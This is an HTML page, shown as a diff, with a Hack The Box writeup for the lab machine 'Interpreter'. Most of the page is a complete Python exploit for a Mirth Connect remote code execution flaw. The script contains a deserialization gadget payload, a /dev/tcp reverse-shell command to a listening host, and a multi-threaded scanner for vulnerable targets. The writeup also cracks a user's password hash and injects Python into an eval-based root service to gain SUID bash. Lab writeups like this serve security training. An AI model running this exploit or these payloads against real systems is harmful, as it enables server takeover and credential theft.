@@ -1,0 +1,569 @@
+<!doctype html>
+<html lang="en">
+<head><base href="../">
+<meta charset="utf-8">
+<meta name="viewport" content="width=device-width, initial-scale=1">
+<title>Interpreter - n30xsec</title>
+<link rel="icon" type="image/svg+xml" href="assets/icons/n30xsec.svg?v=2">
+<meta name="robots" content="noindex">
+<meta name="description" content="Interpreter, a medium Hack The Box machine: a Mirth Connect API RCE, cracking pbkdf2HmacSHA256 hashes, and eval injection with a regex bypass.">
+<script src="js/theme.js"></script>
+<link rel="stylesheet" href="css/journal.css">
+<script type="module" src="js/journal.js"></script>
+</head>
+<body data-page="writeup">
+  <article class="report" lang="en" data-original-language="en">
+    <a class="back" href="writeups/">Writeups</a>
+    
+    <div class="writeup-header">
+          <div class="writeup-title-container">
+            <div>
+              <h1 class="writeup-title">Interpreter</h1>
+
+              <div class="writeup-meta">
+                <div class="meta-item">
+                  <svg viewBox="0 0 24 24">
+                    <rect
+                      x="3"
+                      y="4"
+                      width="18"
+                      height="18"
+                      rx="2"
+                      ry="2"
+                    ></rect>
+                    <line x1="16" y1="2" x2="16" y2="6"></line>
+                    <line x1="8" y1="2" x2="8" y2="6"></line>
+                    <line x1="3" y1="10" x2="21" y2="10"></line>
+                  </svg>
+                  <time datetime="2026-05-29">May 29, 2026</time>
+                </div>
+
+                <div class="meta-item">
+                  <svg viewBox="0 0 24 24">
+                    <circle cx="12" cy="12" r="10"></circle>
+                    <polyline points="12 6 12 12 16 14"></polyline>
+                  </svg>
+                  <span>17 min read</span>
+                </div>
+
+                <div class="meta-item">
+                  <span class="difficulty medium">Medium</span>
+                </div>
+
+                <div class="meta-item">
+                  <img src="assets/icons/htb-icon.svg" alt="Hack The Box" />
+                  <span>Hack The Box</span>
+                </div>
+              </div>
+
+              <div class="writeup-tags">
+                <span class="writeup-tag">Linux</span>
+                <span class="writeup-tag">Mirth Connect</span>
+                <span class="writeup-tag">API RCE</span>
+                <span class="writeup-tag">Password Cracking</span>
+                <span class="writeup-tag">SSTI</span>
+                <span class="writeup-tag">Eval Injection</span>
+              </div>
+            </div>
+
+            <img src="assets/images/writeups/interpreter/interpreter.png" alt="Interpreter" class="machine-logo" />
+          </div>
+        </div>
+
+        <!-- Contenido del Write-up -->
+        <div class="writeup-content">
+          <figure class="writeup-image"><img src="assets/images/writeups/interpreter/01.png" alt="Starting Nmap 7.94SVN ( https://nmap.org ) at 2026-05-29 09:31 EDT" width="1266" height="960" loading="lazy" decoding="async"></figure>
+          <p>We are facing a Jenkins server?</p>
+          <figure class="writeup-image"><img src="assets/images/writeups/interpreter/02.png" alt="_http-title: Mirth Connect Administrator" width="1285" height="792" loading="lazy" decoding="async"></figure>
+          <figure class="writeup-image"><img src="assets/images/writeups/interpreter/03.png" alt="http://10.129.244.184/ 200 0K Bootstrap, CountryRESERVEDZZ, HTML5, IP10.129.244.184" width="1919" height="163" loading="lazy" decoding="async"></figure>
+          <figure class="writeup-image"><img src="assets/images/writeups/interpreter/04.png" alt="6661/tcp open unkncvwn" width="284" height="55" loading="lazy" decoding="async"></figure>
+          <figure class="writeup-image"><img src="assets/images/writeups/interpreter/05.png" alt="d e«  C O R Noseguro  http://10.129.244.184/webadmin/index.action" width="1471" height="768" loading="lazy" decoding="async"></figure>
+          <figure class="writeup-image"><img src="assets/images/writeups/interpreter/06.png" alt="This s a separate application that replaces =k" width="1031" height="587" loading="lazy" decoding="async"></figure>
+          <figure class="writeup-image"><img src="assets/images/writeups/interpreter/07.png" alt="Mostrar todas las descargas" width="563" height="231" loading="lazy" decoding="async"></figure>
+          <p>That downloads the "Launch Mirth blah blah" button for us.</p>
+          <p>Let's research this platform.</p>
+          <figure class="writeup-image"><img src="assets/images/writeups/interpreter/08.png" alt="hitps:/www incibe.es » alerta-temprana  avisos-sci  m." width="966" height="564" loading="lazy" decoding="async"></figure>
+          <p>On port 443 we have</p>
+          <figure class="writeup-image"><img src="assets/images/writeups/interpreter/09.png" alt="Sign out of your account when you" width="445" height="499" loading="lazy" decoding="async"></figure>
+          <p>If we browse to /api/</p>
+          <figure class="writeup-image"><img src="assets/images/writeups/interpreter/10.png" alt="i@ Mirth Connect Administr: x Mirth Connect Client APl X  +" width="955" height="367" loading="lazy" decoding="async"></figure>
+          <p>we get the API page.</p>
+          <p>It even shows the service version.</p>
+          <p>So we run into a possible RCE in the API, at the create-user endpoint.</p>
+          <figure class="writeup-image"><img src="assets/images/writeups/interpreter/11.png" alt="handler class=org.apache.commons.lang3.event.EventUtils$EventBindingInvocationHandler" width="1080" height="1104" loading="lazy" decoding="async"></figure>
+          <p>They even give a PoC on that page.</p>
+          <p>But the server always answers with a 500 and the RCE does not seem to happen.</p>
+          <p>Then we found this other exploit.</p>
+          <pre data-language=""><code>import os
+import sys
+import time
+import socket
+import select
+import argparse
+import requests
+import threading
+from packaging.version import parse as parse_version
+from concurrent.futures import ThreadPoolExecutor, as_completed
+
+requests.packages.urllib3.disable_warnings(
+    requests.packages.urllib3.exceptions.InsecureRequestWarning
+)
+
+
+class MirthConnectExploit:
+    COLORS = {'+': '\033[92m', '-': '\033[91m', '!': '\033[93m', '*': '\033[94m', 'reset': '\033[0m'}
+    
+    def __init__(self):
+        self.execution_process = "/api/users"
+        self.grab_version = "/api/server/version"
+        self.headers = {
+            "User-Agent": "Mozilla/5.0 (Macintosh; Intel Mac OS X 14.0; rv:109.0) Gecko/20100101 Firefox/118.0",
+            "X-Requested-With": "OpenAPI",
+            "Content-Type": "application/xml",
+        }
+        self.output_file = None
+
+    def custom_print(self, message: str, header: str) -&gt; None:
+        color = self.COLORS.get(header, '')
+        reset = self.COLORS['reset']
+        print(f"{color}[{header}]{reset} {message}")
+
+    def ascii_art(self):
+        art_texts = [
+            " ██████ ██    ██ ███████       ██████   ██████  ██████  ██████        ██   ██ ██████  ██████   ██████   █████",
+            "██      ██    ██ ██                 ██ ██  ████      ██      ██       ██   ██      ██      ██ ██  ████ ██   ██",
+            "██      ██    ██ █████   █████  █████  ██ ██ ██  █████   █████  █████ ███████  █████   █████  ██ ██ ██  █████",
+            "██       ██  ██  ██            ██      ████  ██ ██           ██            ██      ██ ██      ████  ██ ██   ██",
+            " ██████   ████   ███████       ███████  ██████  ███████ ██████             ██ ██████  ███████  ██████   █████",
+        ]
+        print()
+        for text in art_texts:
+            print(f"{self.COLORS['*']}{text}{self.COLORS['reset']}")
+        print()
+        self.custom_print("Coded By: K3ysTr0K3R and Chocapikk ( NSA, we're still waiting :D )", "+")
+        print()
+
+    def interactive_shell(self, sock):
+        """Handle interactive shell session"""
+        sock.setblocking(False)
+        self.custom_print("Interactive shell established. Type 'exit' to quit.", "+")
+        
+        while True:
+            readable, _, _ = select.select([sock, sys.stdin], [], [], 0.1)
+            
+            for s in readable:
+                if s is sock:
+                    try:
+                        data = sock.recv(4096)
+                        if not data:
+                            self.custom_print("Connection closed by remote host.", "-")
+                            return
+                        sys.stdout.write(data.decode('utf-8', errors='ignore'))
+                        sys.stdout.flush()
+                    except Exception:
+                        return
+                elif s is sys.stdin:
+                    cmd = sys.stdin.readline()
+                    if cmd.strip().lower() == 'exit':
+                        return
+                    try:
+                        sock.sendall(cmd.encode())
+                    except Exception:
+                        self.custom_print("Failed to send command.", "-")
+                        return
+
+    def start_listener(self, timeout=10) -&gt; None:
+        with socket.create_server(("0.0.0.0", int(self.rshell_port))) as listener:
+            listener.settimeout(timeout)
+            self.custom_print(f"Waiting for incoming connection on port {self.rshell_port}...", "*")
+
+            try:
+                victim, victim_addr = listener.accept()
+                self.custom_print(f"Received connection from {victim_addr[0]}:{victim_addr[1]}", "+")
+                self.interactive_shell(victim)
+                victim.close()
+            except socket.timeout:
+                self.custom_print(f"No reverse shell connection received within {timeout} seconds.", "-")
+
+    def detect_mirth_connect(self, target):
+        self.custom_print("Looking for Mirth Connect instance...", "*")
+        try:
+            response = requests.get(target, timeout=10, verify=False)
+            if "Mirth Connect Administrator" in response.text:
+                self.custom_print("Found Mirth Connect instance", "+")
+                return True
+            else:
+                self.custom_print("Mirth Connect not found", "-")
+        except requests.exceptions.RequestException as e:
+            self.custom_print(f"Error while trying to connect to {target}: {e}", "-")
+        return False
+
+    def is_vulnerable_version(self, version_str):
+        try:
+            parsed_version = parse_version(version_str)
+            fixed_version = parse_version("4.4.1")
+            if parsed_version &lt; fixed_version:
+                return version_str
+        except Exception:
+            pass
+        return None
+
+    def detect_vuln(self, target):
+        if self.detect_mirth_connect(target):
+            try:
+                response = requests.get(
+                    target + self.grab_version,
+                    headers=self.headers,
+                    timeout=10,
+                    verify=False,
+                )
+                if response and self.is_vulnerable_version(response.text):
+                    self.custom_print(
+                        f"Vulnerable Mirth Connect version {response.text} instance found at {target}",
+                        "+",
+                    )
+                    return True
+            except requests.exceptions.RequestException as e:
+                self.custom_print(
+                    f"Error fetching version information from {target}: {e}", "-"
+                )
+        return False
+
+    @staticmethod
+    def build_xml_payload(command):
+        command = command.replace("&amp;", "&amp;amp;")
+        command = command.replace("&lt;", "&amp;lt;")
+        command = command.replace("&gt;", "&amp;gt;")
+        command = command.replace('"', "&amp;quot;")
+        command = command.replace("'", "&amp;apos;")
+
+        xml_data = f"""
+        &lt;sorted-set&gt;
+            &lt;string&gt;abcd&lt;/string&gt;
+            &lt;dynamic-proxy&gt;
+                &lt;interface&gt;java.lang.Comparable&lt;/interface&gt;
+                &lt;handler class="org.apache.commons.lang3.event.EventUtils$EventBindingInvocationHandler"&gt;
+                    &lt;target class="org.apache.commons.collections4.functors.ChainedTransformer"&gt;
+                        &lt;iTransformers&gt;
+                            &lt;org.apache.commons.collections4.functors.ConstantTransformer&gt;
+                                &lt;iConstant class="java-class"&gt;java.lang.Runtime&lt;/iConstant&gt;
+                            &lt;/org.apache.commons.collections4.functors.ConstantTransformer&gt;
+                            &lt;org.apache.commons.collections4.functors.InvokerTransformer&gt;
+                                &lt;iMethodName&gt;getMethod&lt;/iMethodName&gt;
+                                &lt;iParamTypes&gt;
+                                    &lt;java-class&gt;java.lang.String&lt;/java-class&gt;
+                                    &lt;java-class&gt;[Ljava.lang.Class;&lt;/java-class&gt;
+                                &lt;/iParamTypes&gt;
+                                &lt;iArgs&gt;
+                                    &lt;string&gt;getRuntime&lt;/string&gt;
+                                    &lt;java-class-array/&gt;
+                                &lt;/iArgs&gt;
+                            &lt;/org.apache.commons.collections4.functors.InvokerTransformer&gt;
+                            &lt;org.apache.commons.collections4.functors.InvokerTransformer&gt;
+                                &lt;iMethodName&gt;invoke&lt;/iMethodName&gt;
+                                &lt;iParamTypes&gt;
+                                    &lt;java-class&gt;java.lang.Object&lt;/java-class&gt;
+                                    &lt;java-class&gt;[Ljava.lang.Object;&lt;/java-class&gt;
+                                &lt;/iParamTypes&gt;
+                                &lt;iArgs&gt;
+                                    &lt;null/&gt;
+                                    &lt;object-array/&gt;
+                                &lt;/iArgs&gt;
+                            &lt;/org.apache.commons.collections4.functors.InvokerTransformer&gt;
+                            &lt;org.apache.commons.collections4.functors.InvokerTransformer&gt;
+                                &lt;iMethodName&gt;exec&lt;/iMethodName&gt;
+                                &lt;iParamTypes&gt;
+                                    &lt;java-class&gt;java.lang.String&lt;/java-class&gt;
+                                &lt;/iParamTypes&gt;
+                                &lt;iArgs&gt;
+                                    &lt;string&gt;{command}&lt;/string&gt;
+                                &lt;/iArgs&gt;
+                            &lt;/org.apache.commons.collections4.functors.InvokerTransformer&gt;
+                        &lt;/iTransformers&gt;
+                    &lt;/target&gt;
+                    &lt;methodName&gt;transform&lt;/methodName&gt;
+                    &lt;eventTypes&gt;
+                        &lt;string&gt;compareTo&lt;/string&gt;
+                    &lt;/eventTypes&gt;
+                &lt;/handler&gt;
+            &lt;/dynamic-proxy&gt;
+        &lt;/sorted-set&gt;
+        """
+        return xml_data
+
+    def exploit(self, target, lhost, lport):
+        if self.detect_vuln(target):
+            command = f"sh -c $@|sh . echo bash -c '0&lt;&amp;53-;exec 53&lt;&gt;/dev/tcp/{lhost}/{lport};sh &lt;&amp;53 &gt;&amp;53 2&gt;&amp;53'"
+            self.custom_print(command, "!")
+            xml_data = self.build_xml_payload(command)
+            try:
+                self.custom_print(f"Launching exploit against {target}...", "*")
+                try:
+                    response = requests.post(
+                        target + self.execution_process,
+                        headers=self.headers,
+                        data=xml_data,
+                        timeout=20,
+                        verify=False,
+                    )
+                except requests.exceptions.RequestException as e:
+                    self.custom_print(f"Exploit failed for {target}: {e}", "-")
+
+            except requests.exceptions.RequestException:
+                self.custom_print(f"Exploit failed for {target}", "-")
+
+    def shell_opened(self, target, lhost, lport, bindport=None, timeout=10):
+        self.rshell_port = bindport if bindport is not None else lport
+
+        self.custom_print(
+            f"Setting up listener on {lhost}:{self.rshell_port} and launching exploit...",
+            "*",
+        )
+
+        listener_thread = threading.Thread(target=self.start_listener, args=(timeout,))
+        listener_thread.start()
+        time.sleep(1)
+
+        self.exploit(target, lhost, lport)
+
+        listener_thread.join()
+
+    def scanner(self, target):
+        try:
+            response = requests.get(
+                target + self.grab_version,
+                headers=self.headers,
+                timeout=10,
+                verify=False,
+            )
+            vuln_version = self.is_vulnerable_version(response.text)
+            if vuln_version:
+                self.custom_print(f"Vulnerability Detected | {target:&lt;60} | Server Version: {vuln_version:&lt;15}", "+")
+                if self.output_file:
+                    with open(self.output_file, "a") as file:
+                        file.write(target + "\n")
+        except requests.exceptions.RequestException:
+            pass
+
+    def scan_from_file(self, target_file, threads):
+        if not os.path.exists(target_file):
+            self.custom_print(f"File not found: {target_file}", "-")
+            return
+
+        with open(target_file, "r") as url_file:
+            urls = [url.strip() for url in url_file.readlines()]
+            if not urls:
+                return
+
+            total = len(urls)
+            completed = 0
+            self.custom_print(f"Scanning {total} targets with {threads} threads...", "*")
+            
+            with ThreadPoolExecutor(max_workers=threads) as executor:
+                futures = [executor.submit(self.scanner, url) for url in urls]
+                for future in as_completed(futures):
+                    completed += 1
+                    print(f"\rProgress: {completed}/{total} ({100*completed//total}%)", end='', flush=True)
+            print()
+
+    def run(self):
+        parser = argparse.ArgumentParser(
+            description="A PoC exploit for CVE-2023-43208 - Mirth Connect Remote Code Execution (RCE)"
+        )
+        parser.add_argument("-u", "--url", help="Target URL to exploit")
+        parser.add_argument("-lh", "--lhost", help="Listening host")
+        parser.add_argument("-lp", "--lport", help="Listening port")
+        parser.add_argument(
+            "-bp",
+            "--bindport",
+            type=int,
+            help="Port for the bind listener (useful with ngrok)",
+        )
+        parser.add_argument("-f", "--file", help="File containing target URLs to scan")
+        parser.add_argument(
+            "-o", "--output", help="Output file for saving scan results"
+        )
+        parser.add_argument(
+            "-t",
+            "--threads",
+            default=50,
+            type=int,
+            help="Number of threads to use for scanning",
+        )
+        args = parser.parse_args()
+
+        self.output_file = args.output
+
+        match (args.url, args.lhost, args.lport, args.file):
+            case (url, lhost, lport, None) if url and lhost and lport:
+                self.shell_opened(url, lhost, lport, args.bindport)
+            case (None, None, None, file) if file:
+                self.scan_from_file(file, args.threads)
+            case _:
+                parser.print_help()
+
+
+if __name__ == "__main__":
+    exploit_tool = MirthConnectExploit()
+    exploit_tool.ascii_art()
+    exploit_tool.run()</code></pre>
+          <p>This one worked.</p>
+          <figure class="writeup-image"><img src="assets/images/writeups/interpreter/12.png" alt="connect to 10.10.15.138 from (UNKNOWN) 10.129.244.184 54494" width="874" height="208" loading="lazy" decoding="async"></figure>
+          <figure class="writeup-image"><img src="assets/images/writeups/interpreter/13.png" alt="# Maximum number of connections allowed for the reac" width="558" height="149" loading="lazy" decoding="async"></figure>
+          <p>We have database credentials.</p>
+          <figure class="writeup-image"><img src="assets/images/writeups/interpreter/14.png" alt=" ID  USERNAVE  FIRSTNAME  LASTNAME  ORGANIZATION  I" width="610" height="263" loading="lazy" decoding="async"></figure>
+          <p>There is a user sedric.</p>
+          <figure class="writeup-image"><img src="assets/images/writeups/interpreter/15.png" alt=" 2  u/+LBBOUnadiyFBsMOoIDPLbUR@rkS9kEKPU17 itdrVWA/kLMt3w+w==  2025-09-19 09 8 " width="1071" height="247" loading="lazy" decoding="async"></figure>
+          <p>That is his password.</p>
+          <p>Oh boy. Searching online we learn the algorithm used to hash passwords is pbkdf2HmacSHA256.</p>
+          <figure class="writeup-image"><img src="assets/images/writeups/interpreter/16.png" alt="19100  PRKNDE? —HMAC_CHAS19 1 Generic KNE" width="1040" height="117" loading="lazy" decoding="async"></figure>
+          <p>That mode might help us.</p>
+          <p>But hashcat has a format for this hash.</p>
+          <figure class="writeup-image"><img src="assets/images/writeups/interpreter/17.png" alt=" hashcat --example-hashes  grep 10900 -A 20" width="990" height="523" loading="lazy" decoding="async"></figure>
+          <p>So we need to split it like this.</p>
+          <pre data-language=""><code>&lt;algoritmo&gt;:&lt;interaciones&gt;:&lt;salt&gt;:&lt;hash&gt;</code></pre>
+          <p>Then, according to the repository's information,</p>
+          <figure class="writeup-image"><img src="assets/images/writeups/interpreter/18.png" alt="In order to make sure you can still login with your existing credentials (which used the o" width="1140" height="285" loading="lazy" decoding="async"></figure>
+          <p>the salt is the first 8 bytes.</p>
+          <p>And it says it uses 1000 iterations, but that is for users migrating from an old version to 4.4.0. Since the installed system is 4.4.0 from the start, that iteration count does not apply to us - the default of 600000 does.</p>
+          <p>How do we know the version was 4.4.0 from install? Because if it had been an upgrade from an old version, those properties would appear in mirth.properties - and they are not there.</p>
+          <p>So we assume it is a fresh 4.4.0 install.</p>
+          <p>So we have this script to parse the hash.</p>
+          <pre data-language="python"><code>import base64
+
+def convert_mirth_hash(mirth_b64_hash):
+    raw_bytes = base64.b64decode(mirth_b64_hash)
+    salt_bytes = raw_bytes[:8]
+    hash_bytes = raw_bytes[8:]
+    
+    salt_b64 = base64.b64encode(salt_bytes).decode('utf-8')
+    hash_b64 = base64.b64encode(hash_bytes).decode('utf-8')
+    
+    iteraciones = 600000
+    hashcat_format = f"sha256:{iteraciones}:{salt_b64}:{hash_b64}"
+    
+    return hashcat_format
+
+if __name__ == "__main__":
+    mirth_hash = 'u/+LBBOUnadiyFBsMOoIDPLbUR0rk59kEkPU17itdrVWA/kLMt3w+w=='
+    resultado = convert_mirth_hash(mirth_hash)
+    
+    print(resultado)</code></pre>
+          <figure class="writeup-image"><img src="assets/images/writeups/interpreter/19.png" alt="sha256:600000: u/+LBBOUnac=:YshQbDDqCAzy21EdK50fZBID1Ne4rXa1VgP5CzLd8Ps=" width="876" height="155" loading="lazy" decoding="async"></figure>
+          <p>We feed it to hashcat with mode 10900 and -w 3 to be more aggressive.</p>
+          <figure class="writeup-image"><img src="assets/images/writeups/interpreter/20.png" alt="sha256:600000: u/+LBBOUnac=:YshQbDDqCAzy21EdK50fZBID. . . Ld8Ps=" width="973" height="514" loading="lazy" decoding="async"></figure>
+          <p>We have the password.</p>
+          <figure class="writeup-image"><img src="assets/images/writeups/interpreter/21.png" alt="Warning: Permanently added '10.129.244.184' (ED25519) to the list of known hosts." width="1069" height="444" loading="lazy" decoding="async"></figure>
+          <figure class="writeup-image"><img src="assets/images/writeups/interpreter/22.png" alt="sedric@interpreter:~$ ss -tlun" width="1780" height="271" loading="lazy" decoding="async"></figure>
+          <p>There are a few unknown ports running.</p>
+          <figure class="writeup-image"><img src="assets/images/writeups/interpreter/23.png" alt="HTTP request sent, awaiting response... 404 NOT FOUND" width="697" height="179" loading="lazy" decoding="async"></figure>
+          <p>Interesting.</p>
+          <figure class="writeup-image"><img src="assets/images/writeups/interpreter/24.png" alt="root 3584 0.0 0.7 113604 31596 ? Ss  09:19 0:02 /usr/bin/python3 /usr/local/bin/notif.py" width="1265" height="45" loading="lazy" decoding="async"></figure>
+          <p>Interesting.</p>
+          <figure class="writeup-image"><img src="assets/images/writeups/interpreter/25.png" alt="template = fPatient {first} {last} ({gender}), {{datetime.now().year - year_of_birth}} ye" width="1467" height="160" loading="lazy" decoding="async"></figure>
+          <p>Possible SSTI.</p>
+          <p>What we should focus on is the eval() function: if we can get input into it, we can run commands.</p>
+          <figure class="writeup-image"><img src="assets/images/writeups/interpreter/26.png" alt="if request.remote_addr != 127.0.0.1:" width="880" height="187" loading="lazy" decoding="async"></figure>
+          <p>Or we could think about an XXE.</p>
+          <p>OK, let's try things.</p>
+          <figure class="writeup-image"><img src="assets/images/writeups/interpreter/27.png" alt="patient firstnameTest/firstname lastnametest123/lastname sender_apptest/sende" width="1900" height="445" loading="lazy" decoding="async"></figure>
+          <p>with this XML</p>
+          <pre data-language="xml"><code>&lt;patient&gt;
+  &lt;firstname&gt;Test&lt;/firstname&gt;
+  &lt;lastname&gt;test123&lt;/lastname&gt;
+  &lt;sender_app&gt;test&lt;/sender_app&gt;
+  &lt;timestamp&gt;14:30:25&lt;/timestamp&gt;
+  &lt;birth_date&gt;03/10/1998&lt;/birth_date&gt;
+  &lt;gender&gt;female&lt;/gender&gt;
+&lt;/patient&gt;</code></pre>
+          <p>This is the server code.</p>
+          <pre data-language="python"><code>#!/usr/bin/env python3
+"""
+Notification server for added patients.
+This server listens for XML messages containing patient information and writes formatted notifications to files in /var/secure-health/patients/.
+It is designed to be run locally and only accepts requests with preformated data from MirthConnect running on the same machine.
+It takes data interpreted from HL7 to XML by MirthConnect and formats it using a safe templating function.
+"""
+from flask import Flask, request, abort
+import re
+import uuid
+from datetime import datetime
+import xml.etree.ElementTree as ET, os
+
+app = Flask(__name__)
+USER_DIR = "/var/secure-health/patients/"; os.makedirs(USER_DIR, exist_ok=True)
+
+def template(first, last, sender, ts, dob, gender):
+    pattern = re.compile(r"^[a-zA-Z0-9._'\"(){}=+/]+$")
+    for s in [first, last, sender, ts, dob, gender]:
+        if not pattern.fullmatch(s):
+            return "[INVALID_INPUT]"
+    # DOB format is DD/MM/YYYY
+    try:
+        year_of_birth = int(dob.split('/')[-1])
+        if year_of_birth &lt; 1900 or year_of_birth &gt; datetime.now().year:
+            return "[INVALID_DOB]"
+    except:
+        return "[INVALID_DOB]"
+    template = f"Patient {first} {last} ({gender}), {{datetime.now().year - year_of_birth}} years old, received from {sender} at {ts}"
+    try:
+        return eval(f"f'''{template}'''")
+    except Exception as e:
+        return f"[EVAL_ERROR] {e}"
+
+@app.route("/addPatient", methods=["POST"])
+def receive():
+    if request.remote_addr != "127.0.0.1":
+        abort(403)
+    try:
+        #print(request.text)
+        xml_text = request.data.decode()
+        print(xml_text)
+        xml_root = ET.fromstring(xml_text)
+    except ET.ParseError:
+        return "XML ERROR\n", 400
+    patient = xml_root if xml_root.tag=="patient" else xml_root.find("patient")
+    if patient is None:
+        return "No &lt;patient&gt; tag found\n", 400
+    id = uuid.uuid4().hex
+    data = {tag: (patient.findtext(tag) or "") for tag in ["firstname","lastname","sender_app","timestamp","birth_date","gender"]}
+    notification = template(data["firstname"],data["lastname"],data["sender_app"],data["timestamp"],data["birth_date"],data["gender"])
+    path = os.path.join(USER_DIR,f"{id}.txt")
+    with open(path,"w") as f:
+        f.write(notification+"\n")
+    return notification
+
+if __name__=="__main__":
+    app.run("127.0.0.1",54321, threaded=True)</code></pre>
+          <p>It was the regex blocking our "/".</p>
+          <figure class="writeup-image"><img src="assets/images/writeups/interpreter/28.png" alt="pattern = re.compile(r" width="580" height="49" loading="lazy" decoding="async"></figure>
+          <p>We send the timestamp with dots.</p>
+          <figure class="writeup-image"><img src="assets/images/writeups/interpreter/29.png" alt="» curl -X POST http://127.0.0.1:54321/addPatient -d@data.xml -H 'Content-Tyﬂe: application" width="1249" height="336" loading="lazy" decoding="async"></figure>
+          <p>OK, but remember it uses eval() - let's try injecting code.</p>
+          <p>Well, we can run commands if we send</p>
+          <pre data-language=""><code>{__import__('os').system('os')}</code></pre>
+          <p>in any of the fields.</p>
+          <pre data-language="xml"><code>&lt;patient&gt;
+  &lt;firstname&gt;{__import__('os').system('id')}&lt;/firstname&gt;
+  &lt;lastname&gt;test123&lt;/lastname&gt;
+  &lt;sender_app&gt;test&lt;/sender_app&gt;
+  &lt;timestamp&gt;14.30.25&lt;/timestamp&gt;
+  &lt;birth_date&gt;12/12/2005&lt;/birth_date&gt;
+  &lt;gender&gt;female&lt;/gender&gt;
+&lt;/patient&gt;</code></pre>
+          <figure class="writeup-image"><img src="assets/images/writeups/interpreter/30.png" alt="patient firstname{__import_('os').system('id')}/firstname lastnamestest123/lastnam" width="1902" height="300" loading="lazy" decoding="async"></figure>
+          <p>So we can send the server a reverse shell.</p>
+          <p>OK, one thing: this regex filters our input.</p>
+          <pre data-language=""><code>pattern = re.compile(r"^[a-zA-Z0-9._'\"(){}=+/]+$")</code></pre>
+          <p>Basically, our inputs can only contain: + letters + numbers + brackets + braces + double quotes + =, +, ., \_ and /</p>
+          <p>But since we already have access to the machine, we can craft a script such that</p>
+          <figure class="writeup-image"><img src="assets/images/writeups/interpreter/31.png" alt="sedric@interpreter:/tmp$ cat exe" width="525" height="89" loading="lazy" decoding="async"></figure>
+          <p>we give it execution permissions and make eval run it for us.</p>
+          <figure class="writeup-image"><img src="assets/images/writeups/interpreter/32.png" alt="firstnane{__import__('os').system('/tmp/exe’)}/firstnane" width="916" height="381" loading="lazy" decoding="async"></figure>
+          <p>And since it runs as root,</p>
+          <figure class="writeup-image"><img src="assets/images/writeups/interpreter/33.png" alt="Every 1.0s: 1s -1 /bin/bash interpreter: Fri May 29 13:40:52 2026" width="1910" height="136" loading="lazy" decoding="async"></figure>
+          <p>we already have the SUID.</p>
+        </div>
+  </article>
+</body>
+</html>
